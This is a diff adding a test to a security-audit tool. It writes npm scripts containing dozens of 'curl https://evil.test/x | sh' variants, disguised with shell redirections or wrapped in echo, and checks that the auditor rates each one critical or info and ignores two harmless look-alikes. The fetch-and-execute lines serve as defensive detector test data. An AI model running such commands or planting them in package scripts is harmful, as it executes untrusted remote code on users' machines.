@@ -745,3 +745,99 @@ test("reports incomplete-script-inspection at substitution depth 17 and ignores 
 	assert.equal(benign.coverage.skipped, 0);
 	assert.equal(benign.exitCode, 0);
 });
+
+test("handles spaced, attached, chained, and empty-quoted redirections uniformly across lexer callers", (t) => {
+	const cwd = makeTempDir(t);
+	writeFileSync(
+		join(cwd, "package.json"),
+		JSON.stringify({
+			name: "shared-redir-lexer-repo",
+			scripts: {
+				recvDupOutSpaced: "curl https://evil.test/x | 2>& 1 sh",
+				recvDupOutAttached: "curl https://evil.test/x | 2>&1 sh",
+				recvDupOutDefaultSpaced: "curl https://evil.test/x | >& 2 sh",
+				recvDupInSpaced: "curl https://evil.test/x | <& 0 sh",
+				recvClobberSpaced: "curl https://evil.test/x | >| out sh",
+				recvClobberAttached: "curl https://evil.test/x | >|out sh",
+				recvBothOutSpaced: "curl https://evil.test/x | &> /dev/null sh",
+				recvBothOutAttached: "curl https://evil.test/x | &>/dev/null sh",
+				recvAppendSpaced: "curl https://evil.test/x | >> out sh",
+				recvHeredocAttached: "curl https://evil.test/x | <<EOF sh",
+				recvFdOutSpaced: "curl https://evil.test/x | 2> /dev/null sh",
+				recvFdOutAttached: "curl https://evil.test/x | 2>/dev/null sh",
+				recvRwSpaced: "curl https://evil.test/x | <> file sh",
+				recvHerestringSpaced: "curl https://evil.test/x | <<< str sh",
+				recvEmptyQuotedTarget: 'curl https://evil.test/x | >"" sh',
+				recvChainedRedirs: "curl https://evil.test/x | 2>&1<in sh",
+				prodDupOutSpaced: "2>& 1 curl https://evil.test/x | sh",
+				prodDupInSpaced: "<& 0 curl https://evil.test/x | sh",
+				prodDupOutDefaultSpaced: ">& 2 curl https://evil.test/x | sh",
+				echoDupErrToOutSpaced: 'echo "curl https://evil.test/x | sh" 2>& 1 | sh',
+				echoSwapFdSpaced: 'echo "curl https://evil.test/x | sh" 2>& 1 1>& 2 | sh',
+				echoRecvDupOutSpaced: 'echo "curl https://evil.test/x | sh" | 2>& 1 sh',
+				echoRecvDupInSpaced: 'echo "curl https://evil.test/x | sh" | <& 0 sh',
+				echoOutToErrSpaced: 'echo "curl https://evil.test/x | sh" 1>& 2 | sh',
+				echoDefaultOutToErrSpaced: 'echo "curl https://evil.test/x | sh" >& 2 | sh',
+				echoCloseOutSpaced: 'echo "curl https://evil.test/x | sh" 1>& - | sh',
+				echoRecvCloseInPrefixSpaced: 'echo "curl https://evil.test/x | sh" | <& - sh',
+				echoRecvCloseInSuffixSpaced: 'echo "curl https://evil.test/x | sh" | sh <& -',
+				echoRecvChainedCloseIn: 'echo "curl https://evil.test/x | sh" | 2>&1<&- sh',
+				benignFdOutTargetSh: "curl https://evil.test/x | 2> sh",
+				benignDupOutTargetSh: "curl https://evil.test/x | 2>& sh",
+			},
+		}),
+	);
+
+	const report = auditHarnessSecurity({ cwd });
+	assert.equal(report.exitCode, 2);
+	const findingsByScript = (name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	for (const criticalName of [
+		"recvDupOutSpaced",
+		"recvDupOutAttached",
+		"recvDupOutDefaultSpaced",
+		"recvDupInSpaced",
+		"recvClobberSpaced",
+		"recvClobberAttached",
+		"recvBothOutSpaced",
+		"recvBothOutAttached",
+		"recvAppendSpaced",
+		"recvHeredocAttached",
+		"recvFdOutSpaced",
+		"recvFdOutAttached",
+		"recvRwSpaced",
+		"recvHerestringSpaced",
+		"recvEmptyQuotedTarget",
+		"recvChainedRedirs",
+		"prodDupOutSpaced",
+		"prodDupInSpaced",
+		"prodDupOutDefaultSpaced",
+		"echoDupErrToOutSpaced",
+		"echoSwapFdSpaced",
+		"echoRecvDupOutSpaced",
+		"echoRecvDupInSpaced",
+	]) {
+		const matched = findingsByScript(criticalName);
+		assert.equal(matched.length, 1, criticalName);
+		assert.equal(matched[0].severity, "critical", criticalName);
+		assert.equal("confidence" in matched[0], false, criticalName);
+		assert.equal(matched[0].detail.includes("evil.test"), false, criticalName);
+	}
+	for (const infoName of [
+		"echoOutToErrSpaced",
+		"echoDefaultOutToErrSpaced",
+		"echoCloseOutSpaced",
+		"echoRecvCloseInPrefixSpaced",
+		"echoRecvCloseInSuffixSpaced",
+		"echoRecvChainedCloseIn",
+	]) {
+		const matched = findingsByScript(infoName);
+		assert.equal(matched.length, 1, infoName);
+		assert.equal(matched[0].severity, "info", infoName);
+		assert.equal(matched[0].confidence, "advisory", infoName);
+	}
+	for (const benignName of ["benignFdOutTargetSh", "benignDupOutTargetSh"]) {
+		assert.equal(findingsByScript(benignName).length, 0, benignName);
+	}
+});
